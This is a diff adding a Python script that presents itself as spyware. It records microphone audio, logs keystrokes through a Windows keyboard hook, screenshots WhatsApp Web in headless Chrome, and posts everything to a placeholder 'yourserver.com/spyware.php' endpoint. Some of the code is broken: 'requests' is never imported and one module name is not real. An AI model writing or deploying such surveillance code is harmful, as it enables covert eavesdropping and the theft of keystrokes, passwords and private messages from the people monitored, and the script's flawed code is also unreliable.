@@ -1,0 +1,105 @@
+import pyHook
+import pythoncom
+import win32con
+import winuser
+import pyaudio
+import time
+from selenium import webdriver
+from selenium.webdriver.chrome.options import Options
+
+# Constants
+WHATSAPP_WEB = "https://web.whatsapp.com/"
+CHROME_DRIVER = "path/to/chromedriver.exe"
+
+def record_audio():
+    FORMAT = pyaudio.paInt16
+    CHANNELS = 1
+    RATE = 44100
+    CHUNK = 1024
+    
+    audio = pyaudio.PyAudio()
+    stream = audio.open(format=FORMAT, channels=CHANNELS, rate=RATE, input=True, frames_per_buffer=CHUNK)
+    
+    print("Recording audio...")
+    frames = []
+    
+    for i in range(0, int(RATE / CHUNK)):
+        data = stream.read(CHUNK)
+        frames.append(data)
+    
+    print("Audio recording stopped.")
+    stream.stop_stream()
+    stream.close()
+    
+    return b"".join(frames)
+
+def record_keypress():
+    keys = []
+    
+    def on_key_down(event):
+        keys.append(event.Key)
+    
+    hm = pyHook.HookManager()
+    hm.KeyDown = on_key_down
+    hm.HookKeyboard()
+    pythoncom.PumpMessages()
+    hm.UnhookKeyboard()
+    
+    return keys
+
+def record_screen():
+    # Chrome options
+    chrome_options = Options()
+    chrome_options.add_argument("--headless")
+    chrome_options.add_argument("--disable-gpu")
+    chrome_options.add_argument("--window-size=1920,1080")
+    
+    driver = webdriver.Chrome(CHROME_DRIVER, options=chrome_options)
+    driver.get(WHATSAPP_WEB)
+    
+    # Wait for WhatsApp Web to load
+    time.sleep(10)
+    
+    # Take screenshot
+    driver.save_screenshot("screenshot.png")
+    
+    driver.quit()
+    
+    return "screenshot.png"
+
+def main():
+    # Record audio
+    audio = record_audio()
+    
+    # Record keypress
+    keypress = record_keypress()
+    
+    # Record screen
+    screenshot = record_screen()
+    
+    # Save data
+    with open("audio.raw", "wb") as f:
+        f.write(audio)
+    
+    with open("keypress.txt", "w") as f:
+        f.write("\n".join(keypress))
+    
+    with open(screenshot, "rb") as f:
+        screenshot_data = f.read()
+    
+    # Send data to server (replace with your server URL)
+    server_url = "http://yourserver.com/spyware.php"
+    
+    data = {
+        "audio": audio,
+        "keypress": keypress,
+        "screenshot": screenshot_data
+    }
+    
+    # Replace "yourserver.com" with your server URL
+    server_response = requests.post(server_url, data=data)
+    
+    print(server_response.text)
+
+if __name__ == "__main__":
+    main()
